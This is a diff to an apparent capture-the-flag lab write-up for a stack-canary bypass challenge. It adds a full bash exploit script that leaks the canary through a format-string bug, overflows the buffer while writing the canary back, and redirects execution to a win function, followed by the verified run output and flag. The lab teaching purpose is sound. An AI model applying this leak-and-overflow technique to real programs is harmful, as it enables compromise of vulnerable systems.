@@ -129,7 +129,7 @@ protections: arch=amd64 RELRO=Partial canary=True NX=True PIE=False
     buffer at rbp-: 0x50
     canary at rbp-: 0x8
 [*] Find the printf argument index of the canary: leak %N$p and look for a word ending in 00
-    canary (%15$p): 0xda1199e5a368e700
+    canary (%15$p): 0xac1e0975b02f3800
 [*] Overflow: padding to the canary, the canary itself, saved rbp, then ret + win
     program output: b'Canary preserved.\nFLAG{leak_the_canary_keep_it_alive}\n\n'
 [+] FLAG: FLAG{leak_the_canary_keep_it_alive}
@@ -137,6 +137,54 @@ protections: arch=amd64 RELRO=Partial canary=True NX=True PIE=False
 <!-- END demo-output s08 -->
 
 **Why it works:** the format string leak prints the canary; writing the same 8 bytes back at the right offset keeps `__stack_chk_fail` silent while the return address changes.
+
+### Kali terminal solution
+
+The same lab challenge solved from a Kali Linux terminal with standard tools (verified: the script below is run by `run_all.py` and must print the flag, see `RESULTS.md`).
+
+<!-- BEGIN demo-kali s08 -->
+_File: `challenges/pwn/scripts/lab/solves/s08_canary_bypass.sh` (run from `solves/`)_
+
+```bash
+#!/usr/bin/env bash
+# 08 Canary bypass from a Kali terminal: leak the canary with %N$p in the same process (coprocess), overflow keeping it.
+set -eu            # (no pipefail: `cmd | head` would abort on SIGPIPE)
+cd ../public/08
+checksec --file=./chall 2>&1 | grep -E 'RELRO|Stack|Canary|NX|PIE'
+buf=$(objdump -d -M intel ./chall | awk '/<vuln>:/,/^$/' | grep -B5 'call.*fgets' | grep -o 'rbp-0x[0-9a-f]*' | head -1 | cut -d- -f2)
+echo "[*] buffer at rbp-$buf, canary at rbp-0x8 -> $(( buf - 8 )) bytes of padding before the canary"
+coproc P { ./chall; }
+exec {IN}<&"${P[0]}" {OUT}>&"${P[1]}"        # keep the pipes even after the process exits
+echo '%11$p %13$p %15$p %17$p %19$p' >&$OUT
+read -t 5 -r line <&$IN; echo "    leak: $line"
+canary=$(grep -o '0x[0-9a-f]*00\b' <<<"$line" | awk 'length($0) > 14' | head -1)
+echo "[*] canary = $canary (random, lowest byte 00)"
+win=$(nm ./chall | awk '$3=="win"{print "0x"$1}')
+ret=$(ROPgadget --binary ./chall --only ret | awk '/: ret$/ && !f {print $1; f=1}')
+python3 -c "import sys,struct; sys.stdout.buffer.write(b'A'*($buf-8) + struct.pack('<QQQQ', $canary, 0x4242424242424242, $ret, $win) + b'\n')" >&$OUT
+timeout 3 cat <&$IN | tee /tmp/o08 || true
+echo "[+] FLAG: $(grep -ao 'FLAG{[^}]*}' /tmp/o08 | head -1)"
+```
+<!-- END demo-kali s08 -->
+
+Output of the verified run:
+
+<!-- BEGIN demo-kali-output s08 -->
+```text
+$ bash solves/s08_canary_bypass.sh
+RELRO:      Partial RELRO
+    Stack:      Canary found
+    NX:         NX enabled
+    PIE:        No PIE (0x400000)
+[*] buffer at rbp-0x50, canary at rbp-0x8 -> 72 bytes of padding before the canary
+    leak: Name: Hi 0x7f6fae2f7000 0x40128d 0xd0c1e776ea94de00 0x4014e1 0xd0c1e776ea94de00
+[*] canary = 0xd0c1e776ea94de00 (random, lowest byte 00)
+Now your message: Canary preserved.
+FLAG{leak_the_canary_keep_it_alive}
+
+[+] FLAG: FLAG{leak_the_canary_keep_it_alive}
+```
+<!-- END demo-kali-output s08 -->
 
 ## Troubleshooting and advanced approaches
 
